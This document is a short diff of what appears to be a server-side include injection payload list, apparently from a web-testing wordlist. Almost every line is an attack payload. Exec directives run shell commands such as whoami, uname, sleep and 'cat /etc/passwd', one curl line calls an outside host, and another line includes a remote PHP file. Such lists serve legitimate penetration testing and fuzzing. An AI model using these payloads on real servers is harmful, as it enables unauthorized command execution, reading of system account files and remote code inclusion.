@@ -1,5 +1,5 @@
-<!--#echo var="DOCUMENT_URI" -->
 <!--#config timefmt="A %B %d %Y %r"-->
+<!--#exec cmd="ls" -->
 </nowiki>
 <pre><!--#exec cmd="ls" --></pre>
 <pre><!--#echo var="DATE_LOCAL" --> </pre>
@@ -11,7 +11,6 @@
 <!--#include virtual="https://crowdshield.com/.testing/rfi_vuln.php" -->
 <!--#include virtual="/" -->
 <!--#exec cmd="cd C:\WINDOWS\System32">
-<!--#exec cmd="whoami" -->
 <!--#config errmsg="File not found, informs users and password"-->
 <!--#exec cmd="uname" -->
 <!--#exec cmd="cat /etc/passwd" -->
@@ -21,8 +20,6 @@
 <!--#exec cmd="curl http://sn1persecurity.com/.testing/rfi_vuln.php" -->
 <!--#exec cmd="perl -e 'print "X"*5000'" -->
 <!--#exec cmd="whoami"-->
-<!--#exec cmd="sleep 5" -->
-<!--#printenv -->
 <!--#exec cmd="sleep 10" -->
 <!--#flastmod virtual="echo.html" -->
 <!--#echo var="auth_type" -->
